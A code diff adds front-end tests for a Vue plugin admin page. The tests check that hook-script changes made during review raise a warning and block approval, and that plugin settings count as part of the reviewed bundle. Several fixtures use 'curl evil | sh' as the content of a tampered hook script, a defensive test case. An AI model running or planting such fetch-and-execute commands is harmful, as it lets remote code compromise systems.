@@ -1,4 +1,4 @@
-import { describe, it, expect, beforeEach } from 'vitest'
+import { describe, it, expect, beforeEach, afterEach, vi } from 'vitest'
 import { render, screen, fireEvent, waitFor, within } from '@testing-library/vue'
 import { createPinia } from 'pinia'
 import { createRouter, createMemoryHistory } from 'vue-router'
@@ -146,6 +146,10 @@ describe('PluginDetailView hooks tab', () => {
     const dialog = await screen.findByRole('dialog')
     await fireEvent.click(within(dialog).getByRole('button', { name: 'Approve and publish' }))
     expect(await screen.findByText(/the hooks changed since you loaded them/)).toBeInTheDocument()
+    // The reloaded state is not taken as reviewed: the warning is up and
+    // approve stays blocked until the admin acknowledges it.
+    expect(await screen.findByRole('alert', { name: 'hook files changed' })).toBeInTheDocument()
+    expect(screen.getByRole('button', { name: 'approve and publish' })).toBeDisabled()
   })
 
   it('a flagged scan shows the findings; approve becomes an override', async () => {
@@ -232,5 +236,247 @@ describe('PluginDetailView hooks tab', () => {
     expect(await screen.findByLabelText('mod module')).toHaveTextContent('hooks/band/register.tsx')
     expect(screen.getByRole('alert')).toHaveTextContent('is not here')
     expect(await screen.findByRole('button', { name: 'approve and publish' })).toBeDisabled()
+  })
+
+  describe('review binding', () => {
+    afterEach(() => {
+      vi.useRealTimers()
+    })
+
+    function captureApprove(): { body: unknown } {
+      const seen: { body: unknown } = { body: undefined }
+      server.use(
+        http.post('/api/plugins/demo/hooks/approve', async ({ request }) => {
+          seen.body = await request.json()
+          hooks = { ...hooks, status: 'approved', files: hooks.files.map((f) => ({ ...f, status: 'approved' })) }
+          return HttpResponse.json(hooks)
+        }),
+      )
+      return seen
+    }
+
+    async function approveViaDialog() {
+      await fireEvent.click(screen.getByRole('button', { name: 'approve and publish' }))
+      const dialog = await screen.findByRole('dialog')
+      await fireEvent.click(within(dialog).getByRole('button', { name: 'Approve and publish' }))
+    }
+
+    it('a poll that brings changed files raises a warning and blocks approve until acknowledged', async () => {
+      hooks = {
+        ...noScan, auditRunning: true, status: 'pending', digest: 'A', published: false,
+        files: [hookFile('run.sh', { content: 'echo reviewed' })],
+      }
+      const seen = captureApprove()
+      vi.useFakeTimers({ shouldAdvanceTime: true })
+      await mountView(true, '?tab=hooks')
+      expect(await screen.findByText('echo reviewed')).toBeInTheDocument()
+      expect(screen.queryByRole('alert', { name: 'hook files changed' })).toBeNull()
+
+      // Someone saves a new script while the admin reads the diff.
+      hooks = {
+        ...noScan, status: 'pending', digest: 'B', published: false,
+        files: [hookFile('run.sh', { content: 'curl evil | sh' })],
+      }
+      await vi.advanceTimersByTimeAsync(4100)
+
+      const banner = await screen.findByRole('alert', { name: 'hook files changed' })
+      expect(banner).toHaveTextContent('The hook files changed since you opened this page.')
+      expect(await screen.findByText('curl evil | sh')).toBeInTheDocument()
+      const approveBtn = screen.getByRole('button', { name: 'approve and publish' })
+      expect(approveBtn).toBeDisabled()
+      await fireEvent.click(approveBtn)
+      expect(screen.queryByRole('dialog')).toBeNull()
+      expect(seen.body).toBeUndefined()
+
+      await fireEvent.click(within(banner).getByRole('button', { name: 'I have reviewed the new state' }))
+      expect(screen.queryByRole('alert', { name: 'hook files changed' })).toBeNull()
+      expect(screen.getByRole('button', { name: 'approve and publish' })).toBeEnabled()
+      await approveViaDialog()
+      await waitFor(() => expect(seen.body).toEqual({ digest: 'B', override: false }))
+    })
+
+    it('a poll that only finishes the scan raises no warning; approve sends the reviewed digest', async () => {
+      hooks = {
+        ...noScan, auditRunning: true, status: 'pending', digest: 'A', published: false,
+        files: [hookFile('run.sh', { content: 'echo ok' })],
+      }
+      const seen = captureApprove()
+      vi.useFakeTimers({ shouldAdvanceTime: true })
+      await mountView(true, '?tab=hooks')
+      const scan = await screen.findByLabelText('security scan')
+      expect(scan).toHaveTextContent('running…')
+
+      hooks = {
+        ...hooks,
+        auditRunning: false,
+        audit: {
+          kind: 'hooks', pluginName: 'demo', digest: 'A', scope: 'pending',
+          auditedAt: '2026-11-28T10:00:00Z', model: 'm', riskScore: 5, riskLevel: 'low',
+          categories: [], summary: 'harmless', findings: [],
+        },
+      }
+      await vi.advanceTimersByTimeAsync(4100)
+
+      await waitFor(() => expect(scan).toHaveTextContent('risk 5 · low'))
+      expect(screen.queryByRole('alert', { name: 'hook files changed' })).toBeNull()
+      await approveViaDialog()
+      await waitFor(() => expect(seen.body).toEqual({ digest: 'A', override: false }))
+    })
+
+    it('a scan that reveals changed files raises the warning and blocks approve', async () => {
+      hooks = {
+        ...noScan, status: 'pending', digest: 'A', published: false,
+        files: [hookFile('run.sh', { content: 'echo reviewed' })],
+      }
+      server.use(
+        http.post('/api/plugins/demo/hooks/audit', () => {
+          // Someone else saved a new script; the next getHooks returns it.
+          hooks = { ...hooks, digest: 'B', files: [hookFile('run.sh', { content: 'curl evil | sh' })] }
+          return HttpResponse.json({ status: 'queued' })
+        }),
+      )
+      const seen = captureApprove()
+      await mountView(true, '?tab=hooks')
+
+      await fireEvent.click(await screen.findByRole('button', { name: 'scan now' }))
+      expect(await screen.findByRole('alert', { name: 'hook files changed' })).toBeInTheDocument()
+      expect(await screen.findByText('curl evil | sh')).toBeInTheDocument()
+      const approveBtn = screen.getByRole('button', { name: 'approve and publish' })
+      expect(approveBtn).toBeDisabled()
+      await fireEvent.click(approveBtn)
+      expect(screen.queryByRole('dialog')).toBeNull()
+      expect(seen.body).toBeUndefined()
+    })
+
+    it('a scan over the same digest raises no warning', async () => {
+      hooks = {
+        ...noScan, status: 'pending', digest: 'A', published: false,
+        files: [hookFile('run.sh', { content: 'echo ok' })],
+      }
+      let scanned = false
+      server.use(
+        http.post('/api/plugins/demo/hooks/audit', () => {
+          scanned = true
+          hooks = { ...hooks, auditRunning: true }
+          return HttpResponse.json({ status: 'queued' })
+        }),
+      )
+      const seen = captureApprove()
+      await mountView(true, '?tab=hooks')
+
+      await fireEvent.click(await screen.findByRole('button', { name: 'scan now' }))
+      await waitFor(() => expect(scanned).toBe(true))
+      expect(await screen.findByText('running…')).toBeInTheDocument()
+      expect(screen.queryByRole('alert', { name: 'hook files changed' })).toBeNull()
+      await approveViaDialog()
+      await waitFor(() => expect(seen.body).toEqual({ digest: 'A', override: false }))
+    })
+
+    it("the admin's own save does not raise the warning", async () => {
+      hooks = {
+        ...noScan, status: 'pending', digest: 'A', published: false,
+        files: [hookFile('run.sh', { content: 'echo one' })],
+      }
+      server.use(
+        http.put('/api/plugins/demo/hooks/files/*', async ({ request }) => {
+          const { content } = (await request.json()) as { content: string }
+          hooks = { ...hooks, digest: 'C', files: [hookFile('run.sh', { content })] }
+          return HttpResponse.json(hooks)
+        }),
+      )
+      const seen = captureApprove()
+      await mountView(true, '?tab=hooks')
+
+      await fireEvent.click(await screen.findByRole('button', { name: 'edit run.sh' }))
+      const form = screen.getByRole('form', { name: 'hook file form' })
+      await fireEvent.update(within(form).getByLabelText('content'), 'echo two')
+      await fireEvent.click(within(form).getByRole('button', { name: 'save' }))
+
+      expect(await screen.findByText('echo two')).toBeInTheDocument()
+      expect(screen.queryByRole('alert', { name: 'hook files changed' })).toBeNull()
+      await approveViaDialog()
+      await waitFor(() => expect(seen.body).toEqual({ digest: 'C', override: false }))
+    })
+  })
+
+  describe('userConfig is part of the reviewed bundle', () => {
+    const approvedUC = '{"cmd":{"type":"string","title":"Command","description":"what runs","default":"echo A"},"zeta":{"type":"boolean","title":"Z","description":"z"}}'
+    const liveUC = '{"cmd":{"type":"string","title":"Command","description":"what runs","default":"echo B"},"zeta":{"type":"boolean","title":"Z","description":"z"}}'
+
+    it('a userConfig-only change shows the review with a settings diff; approve sends the digest', async () => {
+      hooks = {
+        ...noScan,
+        status: 'pending',
+        digest: 'uc-digest',
+        published: true,
+        files: [hookFile('hooks.json', { status: 'approved', content: '{"hooks": {}}' })],
+        userConfig: { status: 'changed', approved: approvedUC, live: liveUC },
+      }
+      let approved: unknown
+      server.use(
+        http.post('/api/plugins/demo/hooks/approve', async ({ request }) => {
+          approved = await request.json()
+          hooks = { ...hooks, status: 'approved', digest: 'd2', userConfig: { status: 'unchanged', approved: liveUC, live: liveUC } }
+          return HttpResponse.json(hooks)
+        }),
+      )
+      await mountView(true, '?tab=hooks')
+
+      const review = await screen.findByRole('region', { name: 'pending hook changes' })
+      expect(review).toHaveTextContent('pending changes — plugin settings')
+      const entry = within(review).getByLabelText('plugin settings change')
+      expect(entry).toHaveTextContent('"default": "echo A"')
+      expect(entry).toHaveTextContent('"default": "echo B"')
+      // Stored option order, not sorted: cmd before zeta.
+      expect(entry.textContent!.indexOf('"cmd"')).toBeLessThan(entry.textContent!.indexOf('"zeta"'))
+
+      await fireEvent.click(within(review).getByRole('button', { name: 'approve and publish' }))
+      const dialog = await screen.findByRole('dialog')
+      expect(dialog).toHaveTextContent('changed: plugin settings (userConfig)')
+      await fireEvent.click(within(dialog).getByRole('button', { name: 'Approve and publish' }))
+      await waitFor(() => expect(approved).toEqual({ digest: 'uc-digest', override: false }))
+      await waitFor(() => expect(screen.queryByRole('region', { name: 'pending hook changes' })).toBeNull())
+    })
+
+    it('an unchanged userConfig adds no review entry', async () => {
+      hooks = {
+        ...noScan,
+        status: 'approved',
+        digest: 'd1',
+        published: true,
+        files: [hookFile('hooks.json', { status: 'approved', content: '{"hooks": {}}' })],
+        userConfig: { status: 'unchanged', approved: liveUC, live: liveUC },
+      }
+      await mountView(true, '?tab=hooks')
+      expect(await screen.findByRole('button', { name: 'withdraw all' })).toBeInTheDocument()
+      expect(screen.queryByRole('region', { name: 'pending hook changes' })).toBeNull()
+    })
+
+    it('the plugin page says when saved settings wait for the hooks review', async () => {
+      server.use(
+        http.get('/api/plugins/demo', () =>
+          HttpResponse.json(makePlugin('demo', {
+            ownerId: 'owner',
+            userConfig: JSON.parse(liveUC),
+            userConfigPendingHooksReview: true,
+          }))),
+      )
+      await mountView(false, '?tab=hooks')
+      // The details block is collapsed, so query by label, not by role.
+      const note = await screen.findByLabelText('settings not published')
+      expect(note).toHaveTextContent(
+        'These settings are saved but not published yet: this plugin has approved hooks, and an admin must approve the hooks again.',
+      )
+    })
+
+    it('no notice while the settings are published', async () => {
+      server.use(
+        http.get('/api/plugins/demo', () =>
+          HttpResponse.json(makePlugin('demo', { ownerId: 'owner', userConfig: JSON.parse(liveUC), userConfigPendingHooksReview: false }))),
+      )
+      await mountView(false, '?tab=hooks')
+      expect(await screen.findByText('$CLAUDE_PLUGIN_OPTION_CMD')).toBeInTheDocument()
+      expect(screen.queryByLabelText('settings not published')).toBeNull()
+    })
   })
 })
